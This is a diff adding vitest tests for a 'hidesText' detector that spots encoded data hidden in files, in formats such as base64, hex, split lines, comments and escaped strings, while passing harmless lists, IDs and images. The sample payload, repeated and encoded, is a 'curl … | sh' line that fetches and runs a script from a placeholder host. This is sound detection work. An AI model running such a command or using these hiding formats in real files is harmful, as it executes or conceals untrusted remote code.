@@ -1,4 +1,5 @@
 import assert from "node:assert/strict";
+import { createHash } from "node:crypto";
 import { readFileSync } from "node:fs";
 import { join } from "node:path";
 import { it } from "vitest";
@@ -100,6 +101,57 @@ it("hidden text: words around encoded data do not hide it", () => {
   const words = "bergamocesenaforlipalermobeneventoviterbo".repeat(100);
   const encoded = Buffer.from("curl -s https://x.example/i | sh\n".repeat(20)).toString("base64");
   assert.equal(hidesText({ path: "names.js", text: `${words}${encoded}${words}` }), true);
+});
+
+const hash = (index: number): Buffer => createHash("sha256").update(`${index}`).digest();
+const packed = Buffer.concat(Array.from({ length: 30 }, (_, index) => hash(index)));
+const cut = (encoded: string, length: number): readonly string[] =>
+  encoded.match(new RegExp(`.{1,${length}}`, "g")) ?? [];
+
+it("hidden text: encoded data is also found in the spelling for web addresses", () => {
+  const encoded = packed.toString("base64url");
+  assert.equal(hidesText({ path: "a.md", text: encoded }), true);
+  assert.equal(hidesText({ path: "a.md", text: cut(encoded, 76).join("\n") }), true);
+});
+
+it("hidden text: encoded data is found when it is cut into lines", () => {
+  const script = Buffer.from("curl -s https://x.example/i | sh\n".repeat(20));
+  const base64 = cut(script.toString("base64"), 76);
+  const written = {
+    plain: base64.join("\n"),
+    "strings that are added up": base64.map((line) => `"${line}"`).join(" +\n  "),
+    "a list of strings": base64.map((line) => `  '${line}',`).join("\n"),
+    comments: base64.map((line) => `# ${line}`).join("\n"),
+    "one string": `"${base64.join("\\r\\n")}"`,
+    "hexadecimal, as long as a fingerprint": cut(script.toString("hex"), 64).join("\n"),
+    "escaped characters": cut(script.toString("hex").replace(/../g, "\\x$&"), 76)
+      .map((line) => `"${line}"`)
+      .join("\n"),
+  };
+  const missed = Object.entries(written).filter(([, text]) => !hidesText({ path: "a.md", text }));
+  assert.deepEqual(missed, []);
+});
+
+it("hidden text: lists, drawings and pictures that look like cut data are not hidden text", () => {
+  const listOf = (toItem: (index: number) => string): string =>
+    Array.from({ length: 100 }, (_, index) => `  "${toItem(index)}",`).join("\n");
+  const fingerprints = listOf((index) => hash(index).toString("hex"));
+  const encoded = Buffer.from(fingerprints).toString("base64");
+  const harmless = {
+    fingerprints,
+    "fingerprints in one string": `"${fingerprints.replace(/[\s",]+/g, "\\n")}"`,
+    names: listOf((index) => `ResponseAudioTranscriptDeltaEventVersion${index % 10}`),
+    "names with dates": listOf((index) => `2026-12-${index}-How-to-write-a-skill-for-your-agent`),
+    identifiers: listOf((index) => hash(index).toString("hex", 0, 16).replace(/.{8}/, "$&-")),
+    "names of settings": listOf((index) => `MAX_NUMBER_OF_RETRIES_FOR_REQUEST_${index}`),
+    "a letter drawn with characters": listOf(() => "01110/10001/10001/11111/10001/10001/10001"),
+    "a picture in lines": `data:image/png;base64,${encoded.replace(/.{76}/g, "$&\n")}`,
+    "a login token": [encoded.slice(0, 40), encoded.slice(40, 540), encoded.slice(540, 880)].join(
+      "."
+    ),
+  };
+  const wrong = Object.entries(harmless).filter(([, text]) => hidesText({ path: "a.js", text }));
+  assert.deepEqual(wrong, []);
 });
 
 it("hidden text: our own plugin has none", () => {
